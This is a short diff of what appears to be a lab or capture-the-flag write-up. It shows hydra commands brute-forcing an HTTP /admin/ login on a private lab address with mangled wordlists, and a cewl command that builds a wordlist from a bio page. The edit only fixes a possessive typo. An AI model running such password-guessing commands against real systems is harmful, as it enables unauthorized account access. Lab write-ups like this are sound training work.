@@ -54,7 +54,7 @@ hydra -l frodo -P frodo.mangled.txt -s 80 -f 10.0.5.23 http-get /admin/
 hydra -l samwise -P samwise.mangled.txt -s 80 -f 10.0.5.23 http-get /admin/
 ```
 ![image](https://user-images.githubusercontent.com/90120192/192579498-2c8cae34-fa01-46b8-8dc5-a5df78b9c7e8.png)
-This was the original output, but we know its wrong because we were given the hint that samwise's password starts with an R, as well as Bilbo
+This was the original output, but we know its wrong because we were given the hint that samwise's password starts with an R, as well as Bilbo's
 * New strategy:
 ```
 cewl -d 1 http://10.0.5.21/bios/frodo -w frodo2.txt
